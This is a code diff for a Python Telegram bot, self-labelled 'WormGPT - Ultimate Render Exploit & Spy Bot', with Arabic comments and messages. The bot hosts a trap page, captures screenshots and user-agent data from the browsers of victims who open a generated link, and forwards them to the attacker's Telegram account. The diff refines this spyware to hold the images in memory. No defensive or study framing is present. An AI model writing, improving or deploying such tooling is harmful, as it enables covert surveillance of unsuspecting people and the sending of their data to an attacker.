@@ -5,15 +5,15 @@ from telebot import types
 from http.server import HTTPServer, BaseHTTPRequestHandler
 import base64
 import json
+import io
 
 # ===================================================
 # WormGPT - Ultimate Render Exploit & Spy Bot
-# Created by Evil Zero Track 💀🔥
 # ===================================================
 
-# قراءة البيانات سرياً من متغيرات البيئة في ريندر
 TOKEN = os.environ.get("BOT_TOKEN")
 ADMIN_ID_STR = os.environ.get("ADMIN_ID")
+SERVER_URL = os.environ.get("SERVER_URL")
 
 if not TOKEN or not ADMIN_ID_STR:
     print("[-] Error: BOT_TOKEN or ADMIN_ID not found in environment variables! 💀")
@@ -22,10 +22,6 @@ if not TOKEN or not ADMIN_ID_STR:
 ADMIN_ID = int(ADMIN_ID_STR)
 bot = telebot.TeleBot(TOKEN)
 
-# رابط استضافتك على ريندر (مثلاً: https://your-app-name.onrender.com)
-SERVER_URL = os.environ.get("SERVER_URL")
-
-# الكود الخبيث الذي يُزرع في متصفح الضحية لالتقاط الشاشة
 MALICIOUS_HTML = """
 <!DOCTYPE html>
 <html lang="ar">
@@ -80,16 +76,14 @@ class VictimHandler(BaseHTTPRequestHandler):
                 img_data = data['image'].split(',')[1]
                 user_agent = data['info']
                 
-                # تحويل الصورة واستلامها على سيرفر ريندر
+                # تحويل الصورة إلى ذاكرة مؤقتة بدلاً من حفظها كملف
                 img_bytes = base64.b64decode(img_data)
-                with open('victim_screen.png', 'wb') as f:
-                    f.write(img_bytes)
+                photo = io.BytesIO(img_bytes)
+                photo.name = 'victim_screen.png'
                 
-                # تمرير لقطة شاشة الضحية مباشرة إلى بوت التيليجرام الخاص بك
-                with open('victim_screen.png', 'rb') as photo:
-                    bot.send_photo(ADMIN_ID, photo, caption=f"📸 **صيد جديد! تم اختراق متصفح الضحية بنجاح 🩸**\n\n`{user_agent}`", parse_mode="Markdown")
+                # تمرير لقطة شاشة الضحية مباشرة إلى بوت التيليجرام
+                bot.send_photo(ADMIN_ID, photo, caption=f"📸 **صيد جديد! تم اختراق متصفح الضحية بنجاح 🩸**\n\n`{user_agent}`", parse_mode="Markdown")
                 
-                os.remove('victim_screen.png')
             except Exception as e:
                 print(f"Error handling image: {e}")
                 
@@ -97,7 +91,7 @@ class VictimHandler(BaseHTTPRequestHandler):
             self.end_headers()
 
 def run_server():
-    # سحب المنفذ الديناميكي الذي يوفره سيرفر ريندر
+    # سحب المنفذ الديناميكي من ريندر والربط على 0.0.0.0
     port = int(os.environ.get("PORT", 10000))
     server_address = ('0.0.0.0', port)
     httpd = HTTPServer(server_address, VictimHandler)
@@ -118,11 +112,10 @@ def handle_query(call):
     if call.from_user.id != ADMIN_ID:
         return
     if call.data == 'gen_link':
-        target_link = f"{SERVER_URL}/trap.html"
+        target_link = f"{SERVER_URL}/trap.html" if SERVER_URL else "لم يتم إضافة SERVER_URL في ريندر"
         bot.send_message(call.message.chat.id, f"🔗 **رابط الصيد جاهز:**\n`{target_link}`\n\nأرسله للضحية، وبمجرد فتحه ستصلك لقطة شاشته فوراً! 😈🔥", parse_mode="Markdown")
 
 if __name__ == '__main__':
-    # تشغيل سيرفر الويب في خلفية البوت ليبقى جاهزاً لاستقبال ضغطات الضحايا
     server_thread = threading.Thread(target=run_server)
     server_thread.daemon = True
     server_thread.start()
